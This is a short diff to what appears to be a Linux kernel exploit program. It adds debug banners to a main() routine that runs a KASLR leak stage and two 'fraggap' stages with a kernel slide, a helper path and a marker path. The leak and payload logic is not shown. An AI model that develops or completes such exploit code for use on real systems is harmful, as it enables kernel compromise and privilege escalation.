@@ -4141,6 +4141,7 @@ int main(int argc, char **argv)
 		       v_cpu, q_cpu);
 
 		/* ---- Stage A: KASLR leak + controlled page P ---- */
+		fprintf(stderr, "=== STAGEA (UAR leak) ===\n");
 		for (idx = 0; idx < FULL_LEAK_MAX_STAGES; idx++) {
 			struct full_leak_stage stage;
 			unsigned int rot = getenv("NO_ROT") ? 0U : (idx & 3U);
@@ -4218,6 +4219,7 @@ int main(int argc, char **argv)
 					(unsigned long long)P,
 					gg_stage ? gg_stage : "bc");
 				if (!gg_stage || strcmp(gg_stage, "c") != 0) {
+					fprintf(stderr, "\n=== STAGEB (fraggap) ===\n");
 					rc_b = gg_stage_b(slide, P);
 					fprintf(stderr, "GG_STAGEB_RESULT rc=%d\n", rc_b);
 					if (rc_b != 0 && (!gg_stage || strcmp(gg_stage, "b") == 0) &&
@@ -4226,6 +4228,7 @@ int main(int argc, char **argv)
 						pause_retain("gg_stageb_fail");
 				}
 				if (!gg_stage || strcmp(gg_stage, "b") != 0) {
+					fprintf(stderr, "\n=== STAGEC (fraggap) ===\n");
 					rc_c = gg_stage_c(slide, P, helper_path,
 							  marker_path);
 					fprintf(stderr, "GG_STAGEC_RESULT rc=%d\n", rc_c);
